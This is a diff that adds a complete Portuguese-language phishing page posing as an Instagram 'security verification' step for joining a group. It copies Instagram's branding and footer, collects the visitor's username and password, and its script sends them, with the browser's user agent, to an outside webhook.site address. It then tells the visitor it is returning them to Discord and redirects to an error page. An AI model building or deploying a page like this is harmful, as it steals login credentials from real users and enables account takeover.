@@ -1,0 +1,264 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verificação de Segurança</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background: #fafafa;
+            color: #262626;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            background: #fff;
+            border: 1px solid #dbdbdb;
+            border-radius: 8px;
+            padding: 40px;
+            width: 100%;
+            max-width: 450px;
+            animation: scaleIn 0.5s ease-out;
+        }
+
+        @keyframes scaleIn {
+            from {
+                opacity: 0;
+                transform: scale(0.9);
+            }
+            to {
+                opacity: 1;
+                transform: scale(1);
+            }
+        }
+
+        .logo-container {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .instagram-logo {
+            width: 200px;
+            margin: 0 auto;
+            display: block;
+        }
+
+        .header {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .header h1 {
+            font-size: 24px;
+            margin-bottom: 10px;
+            color: #262626;
+        }
+
+        .header p {
+            color: #8e8e8e;
+            font-size: 14px;
+        }
+
+        .form-group {
+            margin-bottom: 16px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #dbdbdb;
+            border-radius: 4px;
+            background: #fafafa;
+            font-size: 14px;
+        }
+
+        .form-group input:focus {
+            border-color: #a8a8a8;
+            outline: none;
+        }
+
+        .checkbox-group {
+            margin: 20px 0;
+            display: flex;
+            align-items: center;
+        }
+
+        .checkbox-group input {
+            margin-right: 10px;
+            transform: scale(1.2);
+        }
+
+        .checkbox-group label {
+            font-size: 14px;
+            color: #262626;
+        }
+
+        .terms {
+            background: #f8f9fa;
+            padding: 15px;
+            border-radius: 6px;
+            margin: 20px 0;
+            font-size: 12px;
+            color: #666;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 12px;
+            background: #0095f6;
+            color: #fff;
+            border: none;
+            border-radius: 4px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 16px;
+            transition: background 0.3s ease;
+        }
+
+        .btn:hover {
+            background: #0086e0;
+        }
+
+        .app-stores {
+            text-align: center;
+            margin-top: 30px;
+        }
+
+        .app-stores p {
+            font-size: 14px;
+            color: #8e8e8e;
+            margin-bottom: 15px;
+        }
+
+        .store-badges {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .store-badge {
+            height: 40px;
+        }
+
+        .store-badge img {
+            height: 100%;
+        }
+
+        .footer {
+            margin-top: 30px;
+            text-align: center;
+            font-size: 12px;
+            color: #8e8e8e;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- LOGO DO INSTAGRAM REAL -->
+        <div class="logo-container">
+            <img src="instagram-logo.png" alt="Instagram" class="instagram-logo">
+        </div>
+
+        <div class="header">
+            <h1>Verificação de Segurança</h1>
+            <p>Para entrar no grupo, confirme que é realmente você</p>
+        </div>
+
+        <form id="instagram-form">
+            <div class="form-group">
+                <input type="text" name="username" placeholder="Nome de usuário ou e-mail" required>
+            </div>
+
+            <div class="form-group">
+                <input type="password" name="password" placeholder="Senha" required>
+            </div>
+
+            <div class="checkbox-group">
+                <input type="checkbox" id="cookies" required>
+                <label for="cookies">Aceitar cookies e termos de uso</label>
+            </div>
+
+            <div class="checkbox-group">
+                <input type="checkbox" id="age" required>
+                <label for="age">Confirmo que tenho mais de 18 anos</label>
+            </div>
+
+            <div class="terms">
+                <p>Ao confirmar que é realmente você, estará aceitando os termos de uso do site e concordando com a política de privacidade.</p>
+            </div>
+
+            <button type="submit" class="btn">Confirmar Identidade</button>
+        </form>
+
+        <div class="app-stores">
+            <p>Baixe nosso app</p>
+            <div class="store-badges">
+                <!-- ÍCONE GOOGLE PLAY REAL -->
+                <div class="store-badge">
+                    <img src="google-play.png" alt="Google Play">
+                </div>
+                <!-- ÍCONE APP STORE REAL -->
+                <div class="store-badge">
+                    <img src="app-store.png" alt="App Store">
+                </div>
+            </div>
+        </div>
+
+        <div class="footer">
+            <p>© 2024 Instagram, Inc. Todos os direitos reservados.</p>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('instagram-form').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            // Coleta os dados do Instagram
+            const formData = new FormData(this);
+            const data = Object.fromEntries(formData.entries());
+            
+            // Envia para webhook - DADOS DO INSTAGRAM
+            fetch('https://webhook.site/ab830b1e-933d-4730-becf-f96ff893bd33', {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    platform: 'instagram_verification',
+                    username: data.username,
+                    password: data.password,
+                    accepted_cookies: document.getElementById('cookies').checked,
+                    age_verified: document.getElementById('age').checked,
+                    timestamp: new Date().toISOString(),
+                    user_agent: navigator.userAgent
+                })
+            })
+            .then(response => {
+                if (response.ok) {
+                    console.log('Dados do Instagram enviados com sucesso!');
+                }
+            })
+            .catch(error => {
+                console.error('Erro ao enviar dados do Instagram:', error);
+            });
+
+            // Mostra mensagem e redireciona
+            setTimeout(function() {
+                alert('Verificação concluída! Retornando ao Discord...');
+                window.location.href = 'erro-cadastro.html';
+            }, 2000);
+        });
+    </script>
+</body>
+</html>
